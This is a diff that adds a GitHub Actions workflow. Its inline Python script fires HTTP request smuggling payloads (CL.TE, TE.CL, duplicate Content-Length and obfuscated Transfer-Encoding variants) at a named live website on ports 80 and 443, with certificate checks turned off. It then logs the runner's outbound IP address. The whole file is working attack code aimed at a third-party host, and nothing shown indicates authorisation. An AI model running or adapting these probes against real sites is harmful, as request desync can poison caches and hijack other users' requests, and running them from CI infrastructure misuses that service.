@@ -1,0 +1,77 @@
+name: desync14680
+on:
+  workflow_dispatch:
+    inputs:
+      tag:
+        description: tag
+        required: false
+        default: 'p1'
+jobs:
+  t:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: run
+        run: |
+          set -u
+          python3 - <<'PY'
+import socket, ssl, re, time
+def recv_all(s, timeout=8, maxb=200000):
+    s.settimeout(timeout); buf=b''
+    try:
+        while len(buf)<maxb:
+            d=s.recv(65536)
+            if not d: break
+            buf+=d
+    except socket.timeout: pass
+    except Exception: pass
+    return buf
+
+def trial(name, host, port, payload, tls, extra=b'', wait=1.5):
+    try:
+        s=socket.create_connection((host,port),10); s.settimeout(10)
+        if tls:
+            ctx=ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
+            ctx.set_alpn_protocols(['http/1.1'])
+            s=ctx.wrap_socket(s, server_hostname=host)
+        t0=time.time(); s.sendall(payload)
+        if extra:
+            time.sleep(wait); s.sendall(extra)
+        d=recv_all(s, timeout=8)
+        codes=[c.decode() for c in re.findall(rb'HTTP/1\.[01] (\d{3})', d)]
+        # count occurrences of body marker
+        print('RESULT %s port=%s tls=%s el=%.2f bytes=%d nresp=%d codes=%s' % (name, port, tls, time.time()-t0, len(d), len(codes), codes), flush=True)
+        s.close()
+    except Exception as e:
+        print('RESULT %s port=%s tls=%s EXC %s %s' % (name, port, tls, type(e).__name__, str(e)[:60]), flush=True)
+
+H='subsonic.com'
+UA='User-Agent: Mozilla/5.0\r\nAccept: */*\r\n'
+tests=[]
+for tls, port in ((False,80),(True,443)):
+    # baseline two pipelined
+    tests.append(('baseline',H,port,(f'GET /fr/ HTTP/1.1\r\nHost: {H}\r\n{UA}Connection: keep-alive\r\n\r\nGET /fr/ HTTP/1.1\r\nHost: {H}\r\n{UA}Connection: close\r\n\r\n').encode(),tls,b'',0))
+    # CL.TE
+    b=b'0\r\n\r\nGET /smuggled14680 HTTP/1.1\r\nHost: '+H.encode()+b'\r\nConnection: keep-alive\r\n\r\n'
+    tests.append(('CLTE',H,port,(f'POST /fr/ HTTP/1.1\r\nHost: {H}\r\n{UA}Content-Length: {len(b)}\r\nTransfer-Encoding: chunked\r\nConnection: keep-alive\r\n\r\n').encode()+b,tls,b'',1.5))
+    # TE.CL
+    sm=b'GET /smuggled14680 HTTP/1.1\r\nHost: '+H.encode()+b'\r\nConnection: keep-alive\r\n\r\n'
+    ch=(('%x\r\n'%len(sm)).encode()+sm+b'\r\n0\r\n\r\n')
+    tests.append(('TECL',H,port,(f'POST /fr/ HTTP/1.1\r\nHost: {H}\r\n{UA}Content-Length: 4\r\nTransfer-Encoding: chunked\r\nConnection: keep-alive\r\n\r\n').encode()+ch,tls,b'',1.5))
+    # CL.CL
+    tests.append(('CLCL',H,port,(f'POST /fr/ HTTP/1.1\r\nHost: {H}\r\n{UA}Content-Length: 0\r\nContent-Length: 45\r\nConnection: keep-alive\r\n\r\nGET /smuggled14680 HTTP/1.1\r\nHost: {H}\r\n\r\n').encode(),tls,b'',0))
+    # TE obfuscation space
+    tests.append(('TE-space',H,port,(f'POST /fr/ HTTP/1.1\r\nHost: {H}\r\n{UA}Transfer-Encoding: chunked \r\nContent-Length: 5\r\nConnection: keep-alive\r\n\r\n0\r\n\r\n').encode(),tls,b'',0))
+    # TE obf xchunked
+    tests.append(('TE-xchunked',H,port,(f'POST /fr/ HTTP/1.1\r\nHost: {H}\r\n{UA}Transfer-Encoding: xchunked\r\nContent-Length: 5\r\nConnection: keep-alive\r\n\r\n0\r\n\r\n').encode(),tls,b'',0))
+    # TE dupe
+    tests.append(('TE-dupe',H,port,(f'POST /fr/ HTTP/1.1\r\nHost: {H}\r\n{UA}Transfer-Encoding: chunked\r\nTransfer-Encoding: identity\r\nContent-Length: 5\r\nConnection: keep-alive\r\n\r\n0\r\n\r\n').encode(),tls,b'',0))
+    # TE.CL with keepalive follow-up
+    tests.append(('TECL+follow',H,port,(f'POST /fr/ HTTP/1.1\r\nHost: {H}\r\n{UA}Content-Length: 4\r\nTransfer-Encoding: chunked\r\nConnection: keep-alive\r\n\r\n').encode()+ch,tls,b'GET /fr/ HTTP/1.1\r\nHost: '+H.encode()+b'\r\nConnection: close\r\n\r\n',1.0))
+    # CL.TE with keepalive follow
+    tests.append(('CLTE+follow',H,port,(f'POST /fr/ HTTP/1.1\r\nHost: {H}\r\n{UA}Content-Length: {len(b)}\r\nTransfer-Encoding: chunked\r\nConnection: keep-alive\r\n\r\n').encode()+b,tls,b'GET /fr/ HTTP/1.1\r\nHost: '+H.encode()+b'\r\nConnection: close\r\n\r\n',1.0))
+for t in tests:
+    trial(*t)
+print('ALLDONE')
+PY
+          curl -s --max-time 8 https://ifconfig.me/ip | sed 's/^/EGRESS=/'
